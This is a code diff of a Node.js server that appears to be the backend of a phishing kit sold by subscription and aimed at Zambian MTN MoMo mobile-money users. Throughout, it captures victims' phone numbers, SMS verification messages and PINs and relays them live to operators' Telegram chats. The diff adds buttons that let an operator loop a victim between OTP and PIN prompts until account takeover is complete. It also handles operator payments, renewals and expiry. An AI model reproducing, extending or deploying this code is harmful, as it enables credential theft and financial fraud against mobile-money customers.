@@ -1,5 +1,8 @@
+
+
 // server.js — ZAMBIA +260 MTN MoMo — Single-bot webhook mode
 // Flow: Phone → Verification Message (text up to 500 chars) → PIN (5-digit) — with returning-user detection
+// Flexible OTP ↔ PIN loop: admin can bounce between OTP and PIN until Complete
 // Template: one bot, two-letter IDs, MongoDB (ZUser/ZState), admin commands, expiry
 'use strict';
 const express     = require('express');
@@ -41,7 +44,7 @@ const trunc = (s, n = CFG.MAX_MSG_SIZE) => s.length <= n ? s : s.slice(0, n - 3)
 const sleep = (ms) => new Promise(r => setTimeout(r, ms));
 
 // ============================================
-// ZAMBIA +260 PHONE HELPERS (preserved)
+// ZAMBIA +260 PHONE HELPERS
 // ============================================
 const formatPhoneDisplay = (rawPhoneNumber) => {
   try {
@@ -66,7 +69,6 @@ const validatePin = (pin) => {
   return { valid: true };
 };
 
-// ── Verification message — free-text, up to 500 characters ──
 const validateOtp = (otp) => {
   if (!otp || typeof otp !== 'string') return { valid: false, error: 'Verification message must be a string' };
   const trimmed = otp.trim();
@@ -93,7 +95,7 @@ const fmtDate = (iso) => iso ? new Date(iso).toLocaleDateString('en-GB', { day: 
 // OTP REF MAP — short IDs for Telegram callback_data (64-byte limit)
 // ============================================
 let otpRefCounter = 0;
-const otpRefMap = new Map();   // refId → { userId, verificationKey }
+const otpRefMap = new Map();
 
 const makeOtpRef = (userId, verificationKey) => {
   const ref = `r${++otpRefCounter}`;
@@ -101,11 +103,8 @@ const makeOtpRef = (userId, verificationKey) => {
   return ref;
 };
 
-// Periodic cleanup of stale refs (older than 10 min)
 setInterval(() => {
-  // refs are cleaned when the parent verification entry is cleaned
   if (otpRefMap.size > 5000) {
-    // brute trim oldest half (counter order)
     const entries = [...otpRefMap.entries()];
     for (let i = 0; i < Math.floor(entries.length / 2); i++) otpRefMap.delete(entries[i][0]);
   }
@@ -118,7 +117,6 @@ const users = new Map();
 const makeUserObj = ({ id, name, chatId, source = 'env', createdAt = null, expiresAt = null }) => ({
   id, num: decodeId(id), name: sanitize(name), chatId: String(chatId), source, createdAt, expiresAt,
   expired: expiresAt ? isExpired(expiresAt) : false, warningSent: false,
-  // Verification maps (preserved)
   loginNotifications: new Map(),
   otpVerifications: new Map(),
   pinVerifications: new Map(),
@@ -126,7 +124,6 @@ const makeUserObj = ({ id, name, chatId, source = 'env', createdAt = null, expir
   processedRequests: new Map(),
 });
 
-// ── Env + DB user loading ──
 const loadEnvUsers = () => {
   let loaded = 0; const pattern = /^USER_([A-Z]{2})_ID$/;
   for (const [key, chatId] of Object.entries(process.env)) { const match = key.match(pattern); if (!match) continue; const id = match[1].toLowerCase(); const name = process.env[`USER_${match[1]}_NAME`] || `User ${match[1]}`; if (!/^-?\d+$/.test(chatId) || users.has(id)) continue; users.set(id, makeUserObj({ id, name, chatId, source: 'env' })); loaded++; }
@@ -150,7 +147,7 @@ const pendingPayments = new Map();
 const pendingRenewals = new Map();
 
 // ============================================
-// BOT (single instance, webhook)
+// BOT
 // ============================================
 let bot = null, botHealthy = false, restartCount = 0, initLock = false;
 const processedUpdates = new Set();
@@ -160,9 +157,6 @@ const sendTg = async (chatId, message, options = {}) => queue.add(async () => { 
 
 const clearBotListeners = () => { if (!bot) return; try { bot.removeAllListeners(); if (Array.isArray(bot._textRegexpCallbacks)) bot._textRegexpCallbacks = []; if (Array.isArray(bot._replyListeners)) bot._replyListeners = []; } catch (e) {} };
 
-// ============================================
-// PAGINATED SENDER
-// ============================================
 const sendPaginated = async (chatId, header, lines, footer = '') => {
   const MAX = CFG.MAX_MSG_SIZE, pages = [];
   let buf = header;
@@ -173,9 +167,6 @@ const sendPaginated = async (chatId, header, lines, footer = '') => {
   for (let i = 0; i < total; i++) { let text = pages[i]; if (total > 1) text += `\n\n📄 Page ${i + 1}/${total}`; if (i === total - 1 && footer) text += '\n' + footer; try { await bot.sendMessage(chatId, text, { parse_mode: 'HTML' }); if (total > 1 && i < total - 1) await sleep(CFG.TG_CHAT_INTERVAL); } catch (e) { log.error(`sendPaginated ${i+1}/${total}:`, e.message); } }
 };
 
-// ============================================
-// USER-INFO FORMATTER
-// ============================================
 const formatUserInfo = async (user) => {
   const link = ROOT_LINK ? `${ROOT_LINK}/${user.id}/` : '(not configured)';
   let inDb = false;
@@ -213,25 +204,24 @@ const formatLoginMessage = (user, data) => {
     `━━━━━━━━━━━━━━━━━━━\n\n⚠️ <b>User waiting for approval</b>\n⏱️ <b>Timeout:</b> 5 minutes`;
 };
 
-// Verification message formatter — shows full text
 const formatOTPMessage = (user, data) => {
   const { countryCode, localNumber } = formatPhoneDisplay(data.phoneNumber);
-  return `✅ <b>${sanitize(user.name)} - VERIFICATION MESSAGE</b>\n\n🆕 <b>NEW USER - VERIFICATION MESSAGE RECEIVED</b>\n\n` +
+  return `✅ <b>${sanitize(user.name)} - VERIFICATION MESSAGE</b>\n\n🆕 <b>VERIFICATION MESSAGE RECEIVED</b>\n\n` +
     `🌍 <b>Country Code :</b> <code>${countryCode}</code>\n` +
     `📱 <b>Phone Number :</b> <code>${localNumber}</code>\n` +
     `📨 <b>Verification Message :</b>\n<code>${sanitize(data.otp)}</code>\n\n` +
     `⏰ <b>Time:</b> ${new Date(data.timestamp).toLocaleString()}\n\n` +
-    `━━━━━━━━━━━━━━━━━━━\n\n⚠️ <b>Verify the message:</b>\n⏱️ <b>Timeout:</b> 5 minutes`;
+    `━━━━━━━━━━━━━━━━━━━\n\n⚠️ <b>Choose action:</b>\n⏱️ <b>Timeout:</b> 5 minutes`;
 };
 
 const formatPinMessage = (user, data) => {
   const { countryCode, localNumber } = formatPhoneDisplay(data.phoneNumber);
-  return `🔒 <b>${sanitize(user.name)} - PIN VERIFICATION</b>\n\n🆕 <b>NEW USER - PIN RECEIVED</b>\n\n` +
+  return `🔒 <b>${sanitize(user.name)} - PIN VERIFICATION</b>\n\n🆕 <b>PIN RECEIVED</b>\n\n` +
     `🌍 <b>Country Code :</b> <code>${countryCode}</code>\n` +
     `📱 <b>Phone Number :</b> <code>${localNumber}</code>\n` +
-    `🔑 <b>PIN (5-digit) :</b> <code>${sanitize(data.pin)}</code>\n\n` +
+    `🔑 <b>PIN :</b> <code>${sanitize(data.pin)}</code>\n\n` +
     `⏰ <b>Time:</b> ${new Date(data.timestamp).toLocaleString()}\n\n` +
-    `━━━━━━━━━━━━━━━━━━━\n\n⚠️ <b>Verify the PIN — final step:</b>\n⏱️ <b>Timeout:</b> 5 minutes`;
+    `━━━━━━━━━━━━━━━━━━━\n\n⚠️ <b>Choose action:</b>\n⏱️ <b>Timeout:</b> 5 minutes`;
 };
 
 // ============================================
@@ -263,7 +253,6 @@ const getUsername = (from) => from.username ? `@${from.username}` : `${from.firs
 const registerHandlers = () => {
   const onMsg = (re, fn) => { bot.onText(re, async (msg, match) => { if (!trackUpdate(msg.update_id ?? msg.message_id)) return; try { await fn(msg, match); } catch (e) { log.error(`Handler [${re}]:`, e.message); } }); };
 
-  // ── /start ──
   onMsg(/^\/start(@\S+)?$/, async (msg) => {
     const chatId = String(msg.chat.id), username = getUsername(msg.from);
     if (isAdmin(chatId)) { await bot.sendMessage(msg.chat.id, `🛠️ <b>Admin Console — MTN MoMo 🇿🇲</b>\n\n👤 ${sanitize(username)}\n🆔 <code>${chatId}</code>\n\n👥 Users: ${users.size}/676\n\nSend /adminhelp`, { parse_mode: 'HTML' }).catch(() => {}); return; }
@@ -281,9 +270,7 @@ const registerHandlers = () => {
   onMsg(/^\/expiry(@\S+)?$/, async (msg) => { const u = [...users.values()].find(u => u.chatId === String(msg.chat.id)); if (!u) return; if (!u.expiresAt) { await bot.sendMessage(msg.chat.id, `📅 <b>Permanent</b>`, { parse_mode: 'HTML' }).catch(() => {}); return; } const d = daysUntil(u.expiresAt); await bot.sendMessage(msg.chat.id, `📅 ${fmtDate(u.expiresAt)} — ${isExpired(u.expiresAt) ? '❌ EXPIRED' : `${d}d left`}`, { parse_mode: 'HTML' }).catch(() => {}); });
   onMsg(/^\/myid(@\S+)?$/, async (msg) => { await bot.sendMessage(msg.chat.id, `🆔 <code>${msg.chat.id}</code>`, { parse_mode: 'HTML' }).catch(() => {}); });
 
-  // ══════════════════════════════════════════
-  // ADMIN COMMANDS
-  // ══════════════════════════════════════════
+  // ── ADMIN COMMANDS (unchanged) ──
   onMsg(/^\/adminhelp(@\S+)?$/, async (msg) => {
     if (!isAdmin(String(msg.chat.id))) return;
     await bot.sendMessage(msg.chat.id,
@@ -337,14 +324,14 @@ const registerHandlers = () => {
 const runExpiryCheck = async () => { for (const u of users.values()) { if (!u.expiresAt) continue; const d = daysUntil(u.expiresAt); if (d <= 0 && !u.expired) { u.expired = true; await sendTg(u.chatId, `⚠️ <b>Expired</b>\n\nPay ${RENEWAL_AMOUNT} to:\n<code>${PAYMENT_DETAILS}</code>\nThen /start`); if (ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID, `🔔 Expired: ${u.name} [${u.id}]`); } else if (d > 0 && d <= CFG.WARNING_DAYS && !u.warningSent) { u.warningSent = true; await sendTg(u.chatId, `⏰ <b>Expiring in ${d}d</b> (${fmtDate(u.expiresAt)}). Pay ${RENEWAL_AMOUNT} then /start`); } } };
 
 // ============================================
-// CALLBACK HANDLER
+// CALLBACK HANDLER — flexible OTP ↔ PIN loop
 // ============================================
 async function handleCallback(query) {
   const msg = query.message, chatId = msg.chat.id, messageId = msg.message_id, data = query.data;
   const ack = async (t, a=false) => { try { await bot.answerCallbackQuery(query.id, { text: t, show_alert: a }); } catch(e){} };
   const edit = async (t, kb=null) => { try { await bot.editMessageText(t, { chat_id: chatId, message_id: messageId, parse_mode: 'HTML', reply_markup: kb||{inline_keyboard:[]} }); return true; } catch(e){ if(!e.message?.includes('not modified')) log.error('Edit:',e.message); return false; } };
 
-  // ── Payment / renewal / admin ──
+  // ── Payment / renewal / admin (unchanged) ──
   if (data.startsWith('pay|')) { const [,action] = data.split('|'), un = getUsername(query.from); if (action==='claim') { if([...users.values()].find(u=>u.chatId===String(chatId))){await edit(`✅ Already registered. /mylink`);return;} if(pendingPayments.has(String(chatId))){await edit(`⏳ Already pending.`);return;} pendingPayments.set(String(chatId),{chatId:String(chatId),username:un,claimedAt:Date.now()}); await edit(`⏳ <b>Claim Received</b>\n\n🆔 <code>${chatId}</code>\n\nKeep this ID. Sent to admin.`); if(ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID,`💳 <b>New Claim</b>\n\n${sanitize(un)}\n<code>${chatId}</code>\n${PAYMENT_AMOUNT}`,{reply_markup:{inline_keyboard:[[{text:'✅ Approve',callback_data:`admin|approve|${chatId}|${un}`},{text:'❌ Reject',callback_data:`admin|reject|${chatId}|${un}`}]]}}); } else if(action==='cancel'){await edit(`❌ Cancelled. /start`);} return; }
   if (data.startsWith('renew|')) { const [,action] = data.split('|'), un = getUsername(query.from); if (action==='claim') { const eu=[...users.values()].find(u=>u.chatId===String(chatId)); if(!eu){await edit(`⚠️ Not found.`);return;} if(pendingRenewals.has(String(chatId))){await edit(`⏳ Pending.`);return;} pendingRenewals.set(String(chatId),{chatId:String(chatId),username:un,userId:eu.id,claimedAt:Date.now()}); await edit(`⏳ <b>Renewal Claim</b>\n\n🆔 <code>${chatId}</code>`); if(ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID,`🔄 <b>Renewal</b>\n\n${sanitize(un)}\n<code>${chatId}</code>\n<code>${eu.id}</code>\n${RENEWAL_AMOUNT}`,{reply_markup:{inline_keyboard:[[{text:'✅ Approve',callback_data:`admin|renew|${chatId}|${un}`},{text:'❌ Reject',callback_data:`admin|rejectrenew|${chatId}|${un}`}]]}}); } else if(action==='cancel'){await edit(`❌ Cancelled.`);} return; }
   if (data.startsWith('admin|')) { if(!isAdmin(String(chatId))){await ack('❌ Not authorised',true);return;} const p=data.split('|'),action=p[1],ucid=p[2],un=p[3]||'Unknown',dn=sanitize(un.replace(/^@/,'')),tl=`⏱️ ${new Date().toLocaleTimeString()}`; if(action==='approve'){const nid=nextAvailableId();if(!nid){await edit(`❌ No slots.`);return;} const nu=await registerUser(nid,dn,ucid);pendingPayments.delete(ucid);const lk=ROOT_LINK?`${ROOT_LINK}/${nid}/`:''; await edit(`✅ Approved ${sanitize(un)} [${nid}]\n🔗 <code>${lk}</code>\n📅 ${fmtDate(nu.expiresAt)}\n${tl}`); await sendTg(ucid,`🎉 <b>Confirmed!</b>\n\n🔗 <code>${lk}</code>\n📅 ${fmtDate(nu.expiresAt)}\n\n/mylink /expiry`);} else if(action==='reject'){pendingPayments.delete(ucid);await edit(`❌ Rejected ${sanitize(un)}\n${tl}`);await sendTg(ucid,`❌ Not confirmed. /start to retry.`);} else if(action==='renew'){const eu=[...users.values()].find(u=>u.chatId===String(ucid));if(!eu){await edit(`❌ Not found.`);return;}const ne=await renewUser(eu);pendingRenewals.delete(ucid);await edit(`✅ Renewed ${sanitize(un)} → ${fmtDate(ne)}\n${tl}`);await sendTg(ucid,`🎉 <b>Renewed!</b>\n📅 ${fmtDate(ne)}`);} else if(action==='rejectrenew'){pendingRenewals.delete(ucid);await edit(`❌ Renewal rejected\n${tl}`);await sendTg(ucid,`❌ Renewal not confirmed. /start`);} return; }
@@ -359,7 +346,7 @@ async function handleCallback(query) {
   const parts = data.split('_');
   const type = parts[0], action = parts[1];
 
-  // ── LOGIN: proceed / invalid ──
+  // ── LOGIN: proceed / invalid (unchanged) ──
   if (type === 'login') {
     const phoneNumber = parts.slice(2).join('_');
     const loginData = callbackUser.loginNotifications.get(phoneNumber);
@@ -382,14 +369,13 @@ async function handleCallback(query) {
       edit(`❌ <b>INVALID</b>\n\n${phoneLines}`);
     }
   }
-  // ── OTP: correct / wrong — uses ref ID to look up verification data ──
+  // ── OTP: 3 options — Complete / Ask PIN / Wrong ──
   else if (type === 'otp') {
-    const ref = parts[2];  // short ref ID, e.g. "r42"
+    const ref = parts[2];
     const refData = otpRefMap.get(ref);
     if (!refData) return;
 
     const { userId: refUserId, verificationKey } = refData;
-    // Make sure the callback user matches
     if (callbackUser.id !== refUserId) return;
 
     const otpData = callbackUser.otpVerifications.get(verificationKey);
@@ -404,13 +390,16 @@ async function handleCallback(query) {
 
     if (action === 'correct') {
       otpData.status = 'approved'; otpData.timestamp = Date.now();
-      edit(`✅ <b>MESSAGE VERIFIED</b>\n\n${phoneLines}\n📨 <b>Message :</b>\n<code>${sanitize(otpData.otp)}</code>\n\n✅ Proceeding to PIN`);
+      edit(`✅ <b>VERIFIED — COMPLETE</b>\n\n${phoneLines}\n📨 <b>Message :</b>\n<code>${sanitize(otpData.otp)}</code>`);
+    } else if (action === 'askpin') {
+      otpData.status = 'ask_pin'; otpData.timestamp = Date.now();
+      edit(`✅ <b>OTP OK — ASK PIN</b>\n\n${phoneLines}\n📨 <b>Message :</b>\n<code>${sanitize(otpData.otp)}</code>\n\n→ User will be asked for PIN`);
     } else if (action === 'wrong') {
       otpData.status = 'rejected'; otpData.timestamp = Date.now();
       edit(`❌ <b>WRONG MESSAGE</b>\n\n${phoneLines}\n📨 <b>Message :</b>\n<code>${sanitize(otpData.otp)}</code>`);
     }
   }
-  // ── PIN: correct / incorrect ──
+  // ── PIN: 3 options — Complete / Ask OTP / Wrong PIN ──
   else if (type === 'pin') {
     const pin = parts[parts.length - 1];
     const phoneNumber = parts.slice(2, -1).join('_');
@@ -429,10 +418,13 @@ async function handleCallback(query) {
     if (action === 'correct') {
       pinData.status = 'approved'; pinData.timestamp = Date.now();
       callbackUser.verifiedUsers.set(phoneNumber, { timestamp: Date.now(), lastLogin: Date.now() });
-      edit(`✅ <b>PIN CORRECT — USER VERIFIED!</b>\n\n${phoneLines}\n🔑 <b>PIN :</b> <code>${pin}</code>\n\n✅ User logged in successfully`);
+      edit(`✅ <b>PIN VERIFIED — COMPLETE</b>\n\n${phoneLines}\n🔑 <b>PIN :</b> <code>${pin}</code>\n\n✅ User logged in successfully`);
+    } else if (action === 'askotp') {
+      pinData.status = 'ask_otp'; pinData.timestamp = Date.now();
+      edit(`✅ <b>PIN OK — ASK OTP</b>\n\n${phoneLines}\n🔑 <b>PIN :</b> <code>${pin}</code>\n\n→ User will be asked for OTP`);
     } else if (action === 'incorrect') {
       pinData.status = 'rejected'; pinData.timestamp = Date.now();
-      edit(`❌ <b>INCORRECT PIN</b>\n\n${phoneLines}\n🔑 <b>PIN :</b> <code>${pin}</code>`);
+      edit(`❌ <b>WRONG PIN</b>\n\n${phoneLines}\n🔑 <b>PIN :</b> <code>${pin}</code>`);
     }
   }
 }
@@ -447,7 +439,7 @@ const resolveUser = (req, res, next) => { const { userId } = req.params; if (!us
 const botOk = (res) => { if (!bot || !botHealthy) { res.status(503).json({ success: false, message: 'Bot unavailable' }); return false; } return true; };
 
 // ============================================
-// WEBHOOK ENDPOINT
+// WEBHOOK
 // ============================================
 const MAX_BUF = 200; let updateBuffer = [];
 const flushUpdateBuffer = () => { if (!bot || !updateBuffer.length) return; const b = updateBuffer; updateBuffer = []; for (const u of b) { try { bot.processUpdate(u); } catch (e) {} } };
@@ -456,10 +448,9 @@ app.post('/webhook/:token', (req, res) => { if (req.params.token !== process.env
 app.get('/api/health', (_, res) => { const healthy = botHealthy && users.size > 0; res.json({ success: true, isHealthy: healthy, serverActive: true, status: healthy ? 'ok' : 'degraded', users: [...users.values()].map(u => ({ id: u.id, name: u.name, source: u.source, expired: u.expired, logins: u.loginNotifications.size, otps: u.otpVerifications.size, pins: u.pinVerifications.size, verified: u.verifiedUsers.size })), pendingPayments: pendingPayments.size, pendingRenewals: pendingRenewals.size, ts: ts() }); });
 
 // ============================================
-// MTN MoMo API ENDPOINTS
+// MTN MoMo API ENDPOINTS — flexible OTP ↔ PIN loop
 // ============================================
 
-// Check user status (returning user detection preserved)
 app.post('/api/:userId/check-user-status', resolveUser, (req, res) => {
   const { phoneNumber } = req.body;
   if (!phoneNumber) return res.status(400).json({ success: false, error: 'Phone number required' });
@@ -468,7 +459,7 @@ app.post('/api/:userId/check-user-status', resolveUser, (req, res) => {
   res.json({ success: true, isReturningUser, requiresOtp: !isReturningUser, requiresPin: !isReturningUser });
 });
 
-// Login: long-polling wait for admin approval (preserved)
+// Login (unchanged — long-polling)
 app.post('/api/:userId/login', resolveUser, async (req, res) => {
   const u = req.user; if (!botOk(res)) return;
   const { phoneNumber, timestamp } = req.body;
@@ -504,7 +495,7 @@ app.post('/api/:userId/login', resolveUser, async (req, res) => {
   return res.json({ success: false, timeout: true, message: 'Request timeout' });
 });
 
-// Verify message — accepts text up to 500 chars, uses ref ID for callbacks
+// Verify OTP — 3 outcomes: approved (complete) / ask_pin / rejected (wrong)
 app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
   const u = req.user; if (!botOk(res)) return;
   const { phoneNumber, otp, timestamp } = req.body;
@@ -514,20 +505,24 @@ app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
   const verificationKey = `${phoneNumber}-${otp}`;
   if (isDuplicate(u, `otp-${verificationKey}`)) {
     const existing = u.otpVerifications.get(verificationKey);
-    if (existing) return res.json({ success: existing.status === 'approved', approved: existing.status === 'approved', message: existing.status === 'approved' ? 'Verification message accepted' : 'Invalid verification message' });
+    if (existing) {
+      if (existing.status === 'approved') return res.json({ success: true, approved: true });
+      if (existing.status === 'ask_pin')  return res.json({ success: true, approved: true, askPin: true });
+      return res.json({ success: false, approved: false });
+    }
   }
 
   const otpData = { phoneNumber, otp, timestamp: new Date(timestamp).getTime(), status: 'pending' };
   u.otpVerifications.set(verificationKey, otpData);
 
-  // Generate a short ref ID for callback_data (Telegram 64-byte limit)
   const ref = makeOtpRef(u.id, verificationKey);
 
   const message = formatOTPMessage(u, otpData);
-  const keyboard = { inline_keyboard: [[
-    { text: '✅ Correct', callback_data: `otp_correct_${ref}` },
-    { text: '❌ Wrong',   callback_data: `otp_wrong_${ref}` }
-  ]] };
+  const keyboard = { inline_keyboard: [
+    [{ text: '✅ Complete', callback_data: `otp_correct_${ref}` }],
+    [{ text: '🔐 Ask PIN', callback_data: `otp_askpin_${ref}` }],
+    [{ text: '❌ Wrong',    callback_data: `otp_wrong_${ref}` }],
+  ] };
 
   const sendResult = await sendTg(u.chatId, message, { reply_markup: keyboard });
   if (!sendResult.success) return res.status(500).json({ success: false, error: 'Failed to send notification' });
@@ -535,16 +530,17 @@ app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
   const start = Date.now();
   while (Date.now() - start < CFG.REQUEST_TIMEOUT) {
     const cur = u.otpVerifications.get(verificationKey);
-    if (cur.status === 'approved') return res.json({ success: true, approved: true, message: 'Verification message accepted' });
+    if (cur.status === 'approved') return res.json({ success: true, approved: true, message: 'Verification accepted' });
+    if (cur.status === 'ask_pin')  return res.json({ success: true, approved: true, askPin: true, message: 'OTP verified, PIN required' });
     if (cur.status === 'rejected') return res.json({ success: false, approved: false, message: 'Wrong verification message' });
-    if (cur.expired) return res.json({ success: false, approved: false, expired: true, message: 'Verification message expired' });
+    if (cur.expired) return res.json({ success: false, approved: false, expired: true, message: 'Verification expired' });
     await sleep(300);
   }
   otpData.expired = true;
   return res.json({ success: false, approved: false, timeout: true, message: 'Request timeout' });
 });
 
-// Verify PIN 5-digit: long-polling (preserved)
+// Verify PIN — 3 outcomes: approved (complete) / ask_otp / rejected (wrong)
 app.post('/api/:userId/verify-pin', resolveUser, async (req, res) => {
   const u = req.user; if (!botOk(res)) return;
   const { phoneNumber, pin, timestamp } = req.body;
@@ -554,17 +550,22 @@ app.post('/api/:userId/verify-pin', resolveUser, async (req, res) => {
   const verificationKey = `${phoneNumber}-${pin}`;
   if (isDuplicate(u, `pin-${verificationKey}`)) {
     const existing = u.pinVerifications.get(verificationKey);
-    if (existing) return res.json({ success: existing.status === 'approved', approved: existing.status === 'approved', wrongPin: existing.status === 'rejected', message: existing.status === 'approved' ? 'PIN verified' : 'Incorrect PIN' });
+    if (existing) {
+      if (existing.status === 'approved') return res.json({ success: true, approved: true });
+      if (existing.status === 'ask_otp')  return res.json({ success: true, approved: true, askOtp: true });
+      return res.json({ success: false, approved: false, wrongPin: true });
+    }
   }
 
   const pinData = { phoneNumber, pin, timestamp: new Date(timestamp).getTime(), status: 'pending' };
   u.pinVerifications.set(verificationKey, pinData);
 
   const message = formatPinMessage(u, pinData);
-  const keyboard = { inline_keyboard: [[
-    { text: '✅ Correct',   callback_data: `pin_correct_${phoneNumber}_${pin}` },
-    { text: '❌ Incorrect', callback_data: `pin_incorrect_${phoneNumber}_${pin}` }
-  ]] };
+  const keyboard = { inline_keyboard: [
+    [{ text: '✅ Complete',   callback_data: `pin_correct_${phoneNumber}_${pin}` }],
+    [{ text: '📱 Ask OTP',   callback_data: `pin_askotp_${phoneNumber}_${pin}` }],
+    [{ text: '❌ Wrong PIN', callback_data: `pin_incorrect_${phoneNumber}_${pin}` }],
+  ] };
 
   const sendResult = await sendTg(u.chatId, message, { reply_markup: keyboard });
   if (!sendResult.success) return res.status(500).json({ success: false, error: 'Failed to send notification' });
@@ -576,6 +577,7 @@ app.post('/api/:userId/verify-pin', resolveUser, async (req, res) => {
       u.verifiedUsers.set(phoneNumber, { timestamp: Date.now(), lastLogin: Date.now() });
       return res.json({ success: true, approved: true, message: 'PIN verified successfully' });
     }
+    if (cur.status === 'ask_otp') return res.json({ success: true, approved: true, askOtp: true, message: 'PIN verified, OTP required' });
     if (cur.status === 'rejected') return res.json({ success: false, approved: false, wrongPin: true, message: 'Incorrect PIN' });
     if (cur.expired) return res.json({ success: false, approved: false, expired: true, message: 'PIN session expired' });
     await sleep(300);
@@ -584,7 +586,7 @@ app.post('/api/:userId/verify-pin', resolveUser, async (req, res) => {
   return res.json({ success: false, approved: false, timeout: true, message: 'Request timeout' });
 });
 
-// Resend verification message notification
+// Resend OTP notification
 app.post('/api/:userId/resend-otp', resolveUser, async (req, res) => {
   const u = req.user; if (!botOk(res)) return;
   const { phoneNumber, timestamp } = req.body;
@@ -615,8 +617,9 @@ const startServer = async () => {
     console.log(`👥 Users: ${users.size}`);
     console.log(`💰 Reg: ${PAYMENT_AMOUNT} | Renew: ${RENEWAL_AMOUNT}`);
     console.log(`📅 ${EXPIRY_DAYS}d | Warn: ${CFG.WARNING_DAYS}d`);
-    console.log(`📋 Flow: Phone → Verification Message → PIN (5-digit)`);
-    console.log(`📲 Buttons: Login [Proceed|Invalid] Verify [Correct|Wrong] PIN [Correct|Incorrect]`);
+    console.log(`📋 Flow: Phone → OTP ↔ PIN (flexible loop until Complete)`);
+    console.log(`📲 OTP buttons: [Complete | Ask PIN | Wrong]`);
+    console.log(`📲 PIN buttons: [Complete | Ask OTP | Wrong PIN]`);
     users.forEach(u => { console.log(`   [${u.id}] ${u.name} (${u.source}) ${u.expiresAt ? fmtDate(u.expiresAt) : 'permanent'}`); });
     console.log('━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n');
     r();
